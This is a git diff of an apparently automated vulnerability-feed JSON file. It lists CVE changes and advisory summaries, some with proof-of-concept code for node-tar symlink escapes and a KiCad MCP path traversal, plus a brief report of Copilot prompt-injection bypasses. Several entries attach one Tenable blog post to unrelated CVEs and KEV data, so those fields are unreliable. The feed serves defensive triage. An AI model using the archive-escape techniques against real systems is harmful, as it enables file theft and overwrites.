@@ -1,147 +1,143 @@
 {
-  "generated": "2026-12-02T09:38:40.533280+00:00",
-  "total": 25,
-  "kev": 0,
-  "zero_day": 3,
+  "generated": "2026-12-03T14:00:55.539013+00:00",
+  "total": 19,
+  "kev": 1,
+  "zero_day": 2,
   "enriched": 0,
-  "high_epss": 1,
+  "high_epss": 2,
   "my_stack": 5,
-  "run_id": "46852835764",
+  "run_id": "47121637827",
   "changes": [
     {
-      "kind": "epss_crossed",
-      "cve": "CVE-2026-102764",
-      "title": null,
-      "link": null,
-      "threshold": 0.5,
-      "old_epss": 0.03154,
-      "new_epss": 0.60662
-    },
-    {
-      "kind": "epss_crossed",
-      "cve": "CVE-2026-109618",
-      "title": null,
-      "link": null,
-      "threshold": 0.5,
-      "old_epss": 0.45083,
-      "new_epss": 0.99999
-    },
-    {
-      "kind": "epss_crossed",
-      "cve": "CVE-2026-109619",
-      "title": null,
-      "link": null,
-      "threshold": 0.5,
-      "old_epss": 0.20754,
-      "new_epss": 0.99999
-    },
-    {
-      "kind": "epss_crossed",
-      "cve": "CVE-2026-123903",
-      "title": null,
-      "link": null,
-      "threshold": 0.1,
-      "old_epss": 0.09228,
-      "new_epss": 0.20709
-    },
-    {
-      "kind": "epss_crossed",
-      "cve": "CVE-2026-129448",
-      "title": null,
-      "link": null,
-      "threshold": 0.5,
-      "old_epss": 0.24159,
-      "new_epss": 0.51769
-    },
-    {
-      "kind": "epss_crossed",
-      "cve": "CVE-2026-40217",
-      "title": null,
-      "link": null,
-      "threshold": 0.5,
-      "old_epss": 0.2063,
-      "new_epss": 0.83124
-    },
-    {
-      "kind": "epss_crossed",
-      "cve": "CVE-2026-59309",
-      "title": null,
-      "link": null,
-      "threshold": 0.5,
-      "old_epss": 0.02284,
-      "new_epss": 0.56032
-    },
-    {
-      "kind": "epss_crossed",
-      "cve": "CVE-2026-59726",
-      "title": null,
-      "link": null,
-      "threshold": 0.1,
-      "old_epss": 0.06244,
-      "new_epss": 0.36425
-    },
-    {
-      "kind": "epss_crossed",
-      "cve": "CVE-2026-76461",
-      "title": null,
-      "link": null,
-      "threshold": 0.1,
-      "old_epss": 0.03285,
-      "new_epss": 0.4016
-    },
-    {
-      "kind": "epss_crossed",
-      "cve": "CVE-2026-90436",
-      "title": null,
-      "link": null,
-      "threshold": 0.5,
-      "old_epss": 0.06551,
-      "new_epss": 0.6022
-    },
-    {
       "kind": "new_stack_hit",
-      "cve": "CVE-2026-123125",
-      "title": "Symfony: Ip Constraint public/private Modes Accept IPv4-Mapped and IPv4-Compatible IPv6 Addresses: SSRF Filter Bypass",
-      "link": "https://github.com/advisories/GHSA-4qpf-57w4-m3wc",
+      "cve": "CVE-2012-1823",
+      "title": "A costly disconnect between marketed vulnerability disclosures and practical reality",
+      "link": "https://www.tenable.com/blog/marketed-vulnerability-disclosure-vs-reality",
       "stack_match": [
-        "linux"
+        "nginx"
       ]
     },
     {
       "kind": "new_stack_hit",
-      "cve": "CVE-2026-140014",
-      "title": "cookie: Private cookie nonces can repeat in processes that fork",
-      "link": "https://github.com/advisories/GHSA-8wcq-xq25-7fhm",
+      "cve": "CVE-2019-11043",
+      "title": "A costly disconnect between marketed vulnerability disclosures and practical reality",
+      "link": "https://www.tenable.com/blog/marketed-vulnerability-disclosure-vs-reality",
+      "stack_match": [
+        "nginx"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2024-36129",
+      "title": "OpenTelemetry Collector gRPC zstd decoder permits pre-authentication memory exhaustion",
+      "link": "https://github.com/advisories/GHSA-vf52-ppm4-c35w",
       "stack_match": [
         "windows"
       ]
     },
     {
       "kind": "new_stack_hit",
-      "cve": "CVE-2026-140099",
-      "title": "Forge: RSA multi-prime private keys are read as two-prime keys, and signatures leak a factor of the modulus",
-      "link": "https://github.com/advisories/GHSA-w73w-hhm4-q25p",
+      "cve": "CVE-2024-4577",
+      "title": "A costly disconnect between marketed vulnerability disclosures and practical reality",
+      "link": "https://www.tenable.com/blog/marketed-vulnerability-disclosure-vs-reality",
       "stack_match": [
-        "node.js"
+        "nginx"
       ]
     },
     {
       "kind": "new_stack_hit",
-      "cve": "CVE-2026-140244",
-      "title": "node-tar: Symlink containment bypass via nested symlink + '..' (lexical linkpath check)",
-      "link": "https://github.com/advisories/GHSA-mhqm-9wj8-w7r4",
+      "cve": "CVE-2026-114625",
+      "title": "A costly disconnect between marketed vulnerability disclosures and practical reality",
+      "link": "https://www.tenable.com/blog/marketed-vulnerability-disclosure-vs-reality",
       "stack_match": [
-        "docker"
+        "nginx"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2026-141546",
+      "title": "KiCad MCP Pro: Variant export tools write outside KICAD_MCP_WORKSPACE_ROOT via unvalidated variant and output_name arguments",
+      "link": "https://github.com/advisories/GHSA-wfmg-598x-58c5",
+      "stack_match": [
+        "docker",
+        "linux",
+        "python"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2026-14535",
+      "title": "Fickling MLAllowlist analysis can miss non-allowlisted imports",
+      "link": "https://github.com/advisories/GHSA-cffv-grgg-g429",
+      "stack_match": [
+        "python"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2026-64858",
+      "title": "vulnerability-operator IDOR exposes vulnerability reports via unauthenticated Report Handler",
+      "link": "https://github.com/advisories/GHSA-6v6c-4cxg-cc93",
+      "stack_match": [
+        "kubernetes"
+      ]
+    },
+    {
+      "kind": "new_stack_hit",
+      "cve": "CVE-2026-97229",
+      "title": "A costly disconnect between marketed vulnerability disclosures and practical reality",
+      "link": "https://www.tenable.com/blog/marketed-vulnerability-disclosure-vs-reality",
+      "stack_match": [
+        "nginx"
       ]
     }
   ],
   "findings": [
     {
-      "id": "https://www.bleepingcomputer.com/news/security/cisa-orders-feds-to-patch-critical-hfs-flaw-exploited-in-attacks-by-thursday/",
-      "title": "CISA orders federal agencies to patch HFS servers by Thursday",
-      "summary": "The US Cybersecurity and Infrastructure Security Agency (CISA) ordered government agencies on Monday to patch a critical Rejetto HFS (HTTP File Server) flaw that hackers are exploiting in the wild. [...]",
-      "link": "https://www.bleepingcomputer.com/news/security/cisa-orders-feds-to-patch-critical-hfs-flaw-exploited-in-attacks-by-thursday/",
-      "published": "2026-12-01T13:08:08+00:00",
+      "id": "https://www.tenable.com/blog/marketed-vulnerability-disclosure-vs-reality",
+      "title": "A costly disconnect between marketed vulnerability disclosures and practical reality",
+      "summary": "AI-driven discovery is accelerating vulnerability disclosures, but the level of attention a disclosure garners does not indicate how likely it is that a threat actor may exploit it. That likelihood, not the headline, should drive response and remediation decisions. Key takeaways Headline attention isn\u2019t a measure of exploitability. The recent 2Shell disclosures (PHP, Brotli, nginx, Ruby) were marketed as the next Log4Shell, but they\u2019re largely standard memory corruption bugs that are far harder to reliably exploit than the announcements suggest. Hype carries real costs. Constant patch-yesterday cycles burn out security, IT, and development teams, forcing rushed triage and fix-or-accept-risk decisions. Meanwhile, less-publicized CVEs with real exploitation get lost in the noise. Disclosers should show their work. Vendors and researchers should explain how they demonstrated exploitation (a controlled lab or a realistic environment?), how reusable the exploit is, and what complexities affect memory safety bugs. Triage on exploitation signals. Beyond CVSS, look at CISA KEV status, whether a reliable public exploit exists, how exposed the deployment is, and what the vulnerable component does. Over the past month, there has been a seemingly endless wave of new 2Shell vulnerability disclosures: PHP , Brotli , nginx , Ruby , and more. The disclosures typically follow a pattern of explaining the criticality of the vulnerability (such as an unauthenticated remote code execution (RCE) vulnerability) that extensive agentic research discovered, and a tease of \u201cand our models were able to demonstrate exploitation.\u201d This message then drives exceptional efforts across organizations seeking to remediate every discoverable instance before the inevitable attack occurs. The reality is that, while the severity and ability to generate a proof of concept (PoC) were genuine, these were, by and large, fairly standard memory corruption vulnerabilities that had great marketing behind them. In",
+      "link": "https://www.tenable.com/blog/marketed-vulnerability-disclosure-vs-reality",
+      "published": "2026-12-03T14:00:00+00:00",
+      "source": "Tenable Security Research",
+      "tags": [
+        "cloud",
+        "research",
+        "vuln"
+      ],
+      "cve_ids": [
+        "CVE-2026-111497",
+        "CVE-2026-123007",
+        "CVE-2026-132825",
+        "CVE-2012-1823",
+        "CVE-2019-11043",
+        "CVE-2024-4577",
+        "CVE-2026-109618",
+        "CVE-2026-109619",
+        "CVE-2026-97229",
+        "CVE-2026-114625"
+      ],
+      "in_kev": true,
+      "kev_date_added": "2022-03-25",
+      "kev_due_date": "2022-04-15",
+      "kev_vendor": "PHP",
+      "kev_product": "PHP",
+      "kev_ransomware": false,
+      "is_zero_day": true,
+      "is_high_severity": true,
+      "is_priority_product": false,
+      "epss": 0.99999,
+      "epss_percentile": 1.0,
+      "stack_match": [
+        "nginx"
+      ]
+    },
+    {
+      "id": "https://www.bleepingcomputer.com/news/security/zero-click-attacks-in-microsoft-365-copilot-enabled-data-theft/",
+      "title": "Zero-Click attacks in Microsoft 365 Copilot enabled data theft",
+      "summary": "Three zero-click attacks, collectively called ReLeak, bypass prompt injection protections in Microsoft 365 Copilot and could let an attacker extract confidential information from internal emails without any interaction from the target. [...]",
+      "link": "https://www.bleepingcomputer.com/news/security/zero-click-attacks-in-microsoft-365-copilot-enabled-data-theft/",
+      "published": "2026-12-03T13:30:00+00:00",
       "source": "Bleeping Computer",
       "tags": [
         "news",
@@ -162,17 +158,20 @@
       "stack_match": []
     },
     {
-      "id": "https://seclists.org/fulldisclosure/2026/Dec/3",
-      "title": "Android Setup Wizard pre-provisioned state escape (Pixel, Samsung, Motorola, others), unpatched, vendor Won't Fix",
-      "summary": "Posted by Major Johnson on Dec 01 Hi all, I'm publishing research on escaping the Android Setup Wizard (OOBE) before a device is provisioned. Google closed my report as Won't Fix, and current retail devices are still affected. Summary On a new or factory-reset device, three independent entry vectors leave the device in a pre-provisioned state (user_setup_complete=0, device_provisioned=0) with interactive access. From there, APKs can be installed and run, permissions...",
-      "link": "https://seclists.org/fulldisclosure/2026/Dec/3",
-      "published": "2026-12-01T21:01:49+00:00",
-      "source": "Full Disclosure",
+      "id": "CVE-2026-141546",
+      "title": "KiCad MCP Pro: Variant export tools write outside KICAD_MCP_WORKSPACE_ROOT via unvalidated variant and output_name arguments",
+      "summary": "## Summary\n\nThe three variant export tools build their output path by joining an unvalidated tool argument onto the output directory, so the write lands wherever that argument points. `KICAD_MCP_WORKSPACE_ROOT` does not contain it.\n\nBoth `variant` and `output_name` work. `variant` has a suffix appended (`_bom.csv`, `_gerber`), while `output_name` has none, so with `output_name` the caller controls the entire final path component.\n\nIt overwrote a pre-existing file outside the workspace root, wrote to an absolute path outside it, and created directories outside it with no KiCad installed at all.\n\nThis is the same class as GHSA-h93v-ccrj-58fw, which was fixed in 4.15.1, in a module that fix did not touch. PR #1720 changed only `src/kicad_mcp/project/creation.py` and two test files, and added no shared guard, so the pattern survives in 4.20.0.\n\n## Affected versions\n\nTested on:\n\n- Repository: https://github.com/oaslananka/kicad-mcp-pro\n- Commit: 70ae5a77b644f039f83e82caa6d4b6b54e54c044 (main, 2026-11-18)\n- Package version: `kicad-mcp-pro` 4.20.0 from PyPI (latest). Everything below ran against the installed wheel; the checkout only supplied line numbers, which match.\n- Python version: 3.13.18\n- OS: Linux (Debian, in Docker)\n\n## Impact\n\nAnyone who can call these MCP tools can write and overwrite files outside the configured workspace root. That is the attacker model your own advisory for GHSA-h93v-ccrj-58fw describes, including an agent steered by prompt injection from a datasheet, a component description or a project file.\n\nAttacker requirements:\n\n- One MCP tool call with chosen arguments.\n- A schematic-capable profile. The tools are **not** in the `default` profile. I enumerated `tools_for_profile` at runtime: they appear in `agent_full`, `builder`, `critic`, `expert`, `full`, `high_speed`, `power`, `schematic`, `schematic_authoring`, `schematic_only` and `simulation`. Your `.env.example:48` documents `KICAD_MCP_PROFILE=full`, and `server.py:2388-2399` materialises the ",
+      "link": "https://github.com/advisories/GHSA-wfmg-598x-58c5",
+      "published": "2026-12-03T02:28:48Z",
+      "source": "GitHub Security Advisories",
       "tags": [
-        "disclosure",
-        "exploit"
+        "github",
+        "advisories",
+        "oss"
       ],
-      "cve_ids": [],
+      "cve_ids": [
+        "CVE-2026-141546"
+      ],
       "in_kev": false,
       "kev_date_added": null,
       "kev_due_date": null,
@@ -181,244 +180,395 @@
       "kev_ransomware": false,
       "is_zero_day": true,
       "is_high_severity": false,
-      "is_priority_product": false,
-      "epss": null,
-      "epss_percentile": null,
-      "stack_match": []
-    },
-    {
-      "id": "https://seclists.org/fulldisclosure/2026/Dec/1",
-      "title": "0day Rubbish batch 19 - 7 advisories (2 unauthenticated) in closed-source products",
-      "summary": "Posted by disclosure via Fulldisclosure on Dec 01 Hello, We are publishing a batch of seven advisories in closed-source products. Each ships a full root-cause analysis and a working proof of concept; details are in the linked pages and in the repository. Summary: 1. Moxa MGate 5121 - CVSS 9.8 unauthenticated root command execution through the local-log clear page's diff action https://0day-rubbish.com/blog/diff-command-injection-root-rce 2. Moxa MGate 5121 - CVSS 9.8...",
-      "link": "https://seclists.org/fulldisclosure/2026/Dec/1",
-      "published": "2026-12-01T20:58:23+00:00",
-      "source": "Full Disclosure",
-      "tags": [
-        "disclosure",
-        "exploit"
-      ],
-      "cve_ids": [],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": true,
-      "is_high_severity": false,
-      "is_priority_product": false,
-      "epss": null,
-      "epss_percentile": null,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-140235",
-      "title": "node-tar parses PAX extended headers by newline-splitting instead of length-delimiting, causing record dropping and forged-field injection",
-      "summary": "### Summary\nnode-tar parses POSIX pax extended headers by splitting the header body on every newline and validating each resulting line's length prefix, instead of consuming length-delimited records as the format specifies. A record whose value contains a newline (which occurs legitimately whenever an archived filename contains a newline) is mishandled two ways: the true record is dropped (the entry falls back to its truncated 100-byte header name), and any post-newline fragment that itself forms a self-valid `<length> key=value` line is applied as a real extended-header field. This is a cross-implementation divergence and an arbitrary PAX-field injection primitive (`path`, `size`, `linkpath`, `mode`, `uid`, `gid`, `mtime`) driven by a single attacker-controlled filename or crafted archive.\n\n### Details\n```ts\n// src/pax.ts:151-167\nconst parseKV = (str) =>\n  str.replace(/\\n$/, '').split('\\n')          // <- splits INSIDE length-valid record values\n     .reduce(parseKVLine, Object.create(null))\nconst parseKVLine = (set, line) => {\n  const n = parseInt(line, 10)\n  // XXX Values with \\n in them will fail this.\n  // Refactor to not be a naive line-by-line parse.\n  if (n !== Buffer.byteLength(line) + 1) return set   // record dropped when its value contained '\\n'\n  line = line.slice((n + ' ').length)\n  // ... a forged '<len> key=value' fragment is then ACCEPTED as a real record\n}\n```\n\nPOSIX pax records are `<len> key=value\\n`, where `<len>` counts the entire record including any newline inside the value. Splitting on `\\n` breaks a record whose value contains a newline into fragments: the leading fragment fails the `n === byteLength+1` check and is discarded, and a trailing fragment such as `24 path=forged-name.txt` passes the check and is applied. The maintainer's own in-code `XXX` comment documents the limitation. A related facet in the same parser: numeric fields are coerced with JavaScript `+v` (src/pax.ts:196, 205), so `size=0x10`, `size=1e3`, `size=1.5`, and `size=In",
-      "link": "https://github.com/advisories/GHSA-rgjp-p5j7-w36x",
-      "published": "2026-12-02T01:38:49Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-140235"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": null,
-      "epss_percentile": null,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-140244",
-      "title": "node-tar: Symlink containment bypass via nested symlink + '..' (lexical linkpath check)",
-      "summary": "### Summary\n\nnode-tar checks that a symlink's target stays inside `cwd`, but the check is lexical. It runs `path.resolve(dirname, linkpath)`, which collapses `..` without following symlinks. Entry 1 `s1 -> .` is accepted because its target is cwd. Entry 2 `s2 -> s1/../secret.txt` resolves lexically to `<cwd>/secret.txt` and is accepted too. On disk the kernel resolves `s1` to cwd first and then applies `..`, so `s2` points to `<cwd>/../secret.txt`, outside the extraction root. Repeating `s1/` climbs further. node-tar rejects the direct form (`../secret.txt` gives TAR_ENTRY_ERROR), so it treats outside-pointing symlinks as in scope. This bypasses the linkpath containment added for GHSA-8qq5-rm4j-mr97 and related advisories.\n\n### Affected\n\ntar 7.5.22 (latest). `src/unpack.ts`, the `[STRIPABSOLUTEPATH]` normalize/startsWith('../') check and the `[SYMLINK]` path (`dist/esm/unpack.js` around lines 224-244 and 511-513).\n\n### Reproduction\n\ntar 7.5.22, tar-stream 3.2.2, node 22, Docker with `--network none`. `secret.txt` sits next to the extraction dir.\n\n```js\nconst tar = require('tar'), tarstream = require('tar-stream'), fs = require('fs'), path = require('path');\nconst base = process.argv[2]; const root = path.join(base,'root'); const ext = path.join(root,'ext');\nfs.mkdirSync(root,{recursive:true}); fs.writeFileSync(path.join(root,'secret.txt'),'CANARY\\n');\nconst ents = {\n direct: [{name:'evil',type:'symlink',linkname:'../secret.txt'}],\n dotdot_via_s1: [{name:'s1',type:'symlink',linkname:'.'},{name:'s2',type:'symlink',linkname:'s1/../secret.txt'}],\n hardlink_via_s1: [{name:'s1',type:'symlink',linkname:'.'},{name:'h',type:'link',linkname:'s1/../secret.txt'}],\n hardlink_abs: [{name:'h',type:'link',linkname:path.join(root,'secret.txt')}],\n file_through_link: [{name:'s1',type:'symlink',linkname:'.'},{name:'s2',type:'symlink',linkname:'s1/..'},{name:'s2/pwn.txt',type:'file',data:'X'}],\n};\n(async()=>{ for (const [k,es] of Object.entries(ents)) {\n  fs.rmSync(ext,{recursive:true,",
-      "link": "https://github.com/advisories/GHSA-mhqm-9wj8-w7r4",
-      "published": "2026-12-02T01:10:55Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-140244"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
       "is_priority_product": false,
       "epss": null,
       "epss_percentile": null,
       "stack_match": [
-        "docker"
+        "docker",
+        "linux",
+        "python"
       ]
     },
     {
-      "id": "CVE-2026-140245",
-      "title": "node-tar: Symlink linkpath containment bypass via entry paths ending in '/.'",
-      "summary": "### Summary\n\nA relative symlink linkpath is validated against path.posix.dirname(entry.path) but created at path.resolve(cwd, entry.path). An entry named 'x/.' shifts the check's base one level shallower, so one '..' is absorbed by the check and the link still escapes the extraction directory, with default options and no warning. Regression in 7.5.5-7.5.22 (introduced by the #450 fix).\n\n### Details\n\n### Mechanism\n\n`[STRIPABSOLUTEPATH]` resolves a relative `linkpath` against `path.posix.dirname(entry.path)` (`src/unpack.ts:286`), but the link is created at `path.resolve(cwd, entry.path)` (`src/unpack.ts:359`).\n\nFor an entry name ending in `/.`, `dirname` returns a base one level shallower than the directory the link is actually created in. The check therefore normalises `x/../outside/secret.txt` to `outside/secret.txt`, which passes `startsWith('../')` at `:291`, while the kernel resolves the link from `cwd` and lands outside the destination.\n\n### Affected\n\n`>= 7.5.5, <= 7.5.22`. The regression was introduced by `e9a1ddb` (the #450 relative-linkpath fix). `7.5.4` rejects the entry with `linkpath contains '..'`.\n\n### Fix\n\n```ts\nconst base = path.posix.dirname(normalize(entry.path))\n```\n\nUsing the same base the filesystem will use makes the check and the write agree. Verified against a 1,464-pair property corpus: 300 buggy pairs rejected, 0 legitimate pairs rejected, 0 new accepts; 677 existing tests pass.\n\n### Notes\n\nDistinct from GHSA-9ppj-qmqm-q256: that finding is a malicious *linkpath* string (`C:..`); here the linkpath is ordinary and the defect is the entry-path base computation. #450 introduced this code, so it is the regression rather than a duplicate.\n\n### Proof of concept\n\nReproduced against the npm-published `tar@7.5.22` (not only a source checkout), with one archive entry and default options:\n\n```js\n{ path: 'x/.', type: 'SymbolicLink', linkpath: '../outside/secret.txt' }\n```\n\n```\npad    x -> ../outside/secret.txt   realpath resolves outside dest   warnings",
-      "link": "https://github.com/advisories/GHSA-jmj2-9c5q-vw73",
-      "published": "2026-12-02T01:09:38Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-140245"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": null,
-      "epss_percentile": null,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-140249",
-      "title": "node-tar: Symlink target escapes the extraction directory through an in-archive symlink chain",
-      "summary": "### Summary\n\nSummary\nWith default options, tar.x() in tar 7.5.5 through 7.5.23 (the latest release) creates a symbolic link that points outside the extraction directory, and raises no warning. The archive needs only a directory and two symlinks. This breaks the README's listed protection that \"Link and SymbolicLink entries are not allowed to target locations outside of the extraction folder.\"\n\nThis is not the TOCTOU case (no one but tar touches the extraction folder) and not an old version: it reproduces on 7.5.23 and on main (eb92e17), with default options.\n\n### Details\n\nx/        Directory\nx/y   ->  ..                    (resolves to cwd: allowed)\nl     ->  x/y/../secret.txt     (checked as cwd/x/secret.txt; really cwd/../secret.txt)\n\n\n - [STRIPABSOLUTEPATH] validates the lexically normalized linkpath, x/secret.txt, which is inside cwd.\n - [SYMLINK] runs ENSURE_NO_SYMLINK on path.resolve(...) of the linkpath, which also removes y/.. before checking, so it never sees that x/y is a symlink.\n - [LINK] then creates the link with the raw linkpath, x/y/../secret.txt. The kernel resolves x/y first (to cwd), then applies .., so l points to cwd/../secret.txt.\n\nRepeating the x/y/ step reaches any absolute path: x/y/ \u00d7 8 followed by ../ \u00d7 16 and etc/hostname fits in the 100-byte ustar linkpath field and points at /etc/hostname. Entry order does not matter; the link can come before or after x/y.\n\nThis is the same chain as the proof of concept in GHSA-83g3-92jg-28cx (CVE-2026-26960). That fix blocked the hardlink created through the chain; the symlink itself is still created. 7.5.3 and 7.5.4 reject it (they refused any .. in a linkpath); the regression came with the relaxation in #450 (\"Allow unpacking symlinks that don't escape cwd\") in 7.5.5. Versions \u2264 7.5.2 also create the link but are already covered by GHSA-8qq5-rm4j-mr97.\n\n\nSuggested fix\n\nCreate the symlink with the same normalized target that [STRIPABSOLUTEPATH] validated, instead of the raw linkpath. Patch against mai",
-      "link": "https://github.com/advisories/GHSA-4pf9-5fpx-xmr6",
-      "published": "2026-12-02T00:57:44Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-140249"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": null,
-      "epss_percentile": null,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-140250",
-      "title": "node-tar: Symlink containment bypass via chained symlinks lets tar.x() create links that resolve outside the extraction directory (regression since 7.5.5)",
-      "summary": "### Summary\n\nWith default options, `tar.x()` in `tar@7.5.22` (and every release since 7.5.5) extracts a symbolic link that resolves outside the extraction directory when the link target passes through another symlink from the same archive and then uses `..` \u2014 for example `sub/up -> ..` followed by `esc -> sub/up/..`. Both symlink-target checks collapse `..` lexically before considering symlinks, so the intermediate symlink is never seen, while the kernel resolves it before applying `..`. With enough nesting the extracted link resolves to `/`.\n\nThis breaks the README guarantee that \"`Link` and `SymbolicLink` entries are not allowed to target locations outside of the extraction folder\", and gives any application that later reads or writes extracted paths file read/write outside the extraction root (the same impact model as GHSA-9ppj-qmqm-q256). It is a regression of the containment added for GHSA-8qq5-rm4j-mr97 (7.5.3\u20137.5.4 reject the chain; 7.5.5\u20137.5.22 accept it), and it also bypasses the `[SYMLINK]` check added for GHSA-83g3-92jg-28cx. A self-contained PoC, measured version matrix, and a remote-read deployment example are below.\n\n### Details\n\n### Malicious archive\n\nThree entries, no file contents needed:\n\n```\nsub/        Directory\nsub/up      SymbolicLink -> ..          lexical: \"sub/..\"    = \".\"    (inside)\nesc         SymbolicLink -> sub/up/..   lexical: \"sub/up/..\" = \"sub\"  (inside)\n```\n\nOn disk, the kernel resolves `esc` as `sub/up` \u2192 `<cwd>`, then `..` \u2192 **parent of `<cwd>`**.\n\n### Root cause 1 \u2014 lexical escape check in `[STRIPABSOLUTEPATH]`\n\n`src/unpack.ts:284-291` at v7.5.22 (`dist/commonjs/unpack.js:278-281`):\n\n```ts\n// Resolve linkpath relative to the entry's directory.\n// `path.posix` is safe to use because we're operating on\n// tar paths, not a filesystem.\nconst entryDir = path.posix.dirname(entry.path)\nconst resolved = path.posix.normalize(\n  path.posix.join(entryDir, parts.join('/')),\n)\n// If the resolved path escapes (starts with ..), reject it\nif (re",
-      "link": "https://github.com/advisories/GHSA-3wwj-8j6r-q339",
-      "published": "2026-12-02T00:54:08Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-140250"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": null,
-      "epss_percentile": null,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-141535",
-      "title": "Addressable URI#hostname strips brackets from hosts that aren't IP literals",
-      "summary": "### Impact\n\n`Addressable::URI.parse` accepts a host in brackets even when the text inside isn't an IPv6 address or an IPvFuture literal, such as `http://[127.0.0.1]/` or `http://[localhost]/`. `#host` keeps the brackets, but `#hostname` strips them, so code that checks `host` and connects to `hostname` checks one name and connects to another. `Net::HTTP` connects to `hostname` when given an Addressable URI.\n\nRFC 3986 \u00a73.2.2 allows brackets only around an IP-literal: an IPv6 address or an IPvFuture literal (`v1.\u2026`). Ruby's `URI` and curl reject anything else. The bracketed form of a name or IPv4 address doesn't resolve: `IPAddr.new(\"[127.0.0.1]\")` raises and `Resolv.getaddresses(\"[127.0.0.1]\")` returns `[]`, while the stripped form resolves normally. A valid IPv6 literal such as `[::1]` isn't affected, because `IPAddr` accepts its bracketed form.\n\nAn application is affected if it:\n\n- parses an untrusted URL with Addressable,\n- checks the destination using `#host`, and permits a host through even if it doesn't resolve, and\n- connects using `#hostname`, for example by passing the Addressable URI to `Net::HTTP`.\n\nThe request then reaches loopback or another internal address that the check would otherwise have blocked. A check that treats names that don't resolve as blocked isn't affected.\n\n### Affected Versions\n\nThis vulnerability affects Addressable >= 2.3.5, where `#hostname` began stripping the brackets from any bracketed host. In earlier versions, `#hostname` doesn't exist or returns the host unchanged. It is fixed in 2.10.0, where `URI.parse`, `URI.new` and the host setters raise `InvalidURIError` for brackets in a host that don't enclose an IPv6 address or an IPvFuture literal, as Ruby's `URI` does.\n\n### Workarounds\n\n- Check the same value used to connect: generally prefer `hostname` over `host` for SSRF checks, avoid checking `host` but then connecting to `hostname`, only connect to the same address that an SSRF check was performed on.\n- Reject a URI whose `host`",
-      "link": "https://github.com/advisories/GHSA-c7j3-jq7p-v3pr",
-      "published": "2026-12-01T23:55:10Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-141535"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "epss": null,
-      "epss_percentile": null,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-141524",
-      "title": "Addressable::Template#match and #extract take variable names from the URI, so a URI can add or reassign variables",
-      "summary": "### Impact\n\n`Addressable::Template#match` and `#extract` take the name of a variable in a `;`, `?` or `&` expression from the URI, not from the template, when the variable isn't exploded. The template `/search{?q}` matches `/search?admin=true` and gives `{\"q\" => nil, \"admin\" => \"true\"}`: the mapping has a variable the template doesn't have, and `q` is missing its value. The URI can also give its value to another of the template's variables, which takes the first value it's given. `/files{;version}/{id}` matches `/files;id=secret/42` and gives `id` the value `\"secret\"`, not the `42` in its place in the path.\n\nA URI Template can only expand such a variable to its own name followed by `=` (Sections 3.2.7 to 3.2.9 of RFC 6570), and matching assigns the parts of a URI \"to the named variables\" (Section 1.4). So these URIs aren't expansions of the template, and the mappings name variables that the URI's text doesn't give them.\n\nAn application is affected if it matches an untrusted URI against a template with an unexploded `;`, `?` or `&` expression, and does one of these:\n\n- uses the mapping's names as a list of the parameters it accepts, for example by passing the whole mapping on to set attributes or to build a database query;\n- trusts that a variable's value comes from where the template puts it, as with a `;` expression before a path variable;\n- uses a processor whose `restore` acts on a value by its name, such as recording an identifier. `restore` is called with the name the URI gives, so a query parameter can make `restore` act again for a variable the template takes from the path. The processor then records the query's value, while the mapping keeps the path's;\n- relies on a processor's `match` pattern to restrict the value of such a variable. Another expression's variable can take the text and give it the restricted variable's name, so the pattern isn't applied.\n\nExploded variables, such as `{?q*}`, aren't affected: the names they take from the URI are kept inside ",
-      "link": "https://github.com/advisories/GHSA-q5vw-6v74-fg2g",
-      "published": "2026-12-01T23:36:55Z",
-      "source": "GitHub Security Advisories",
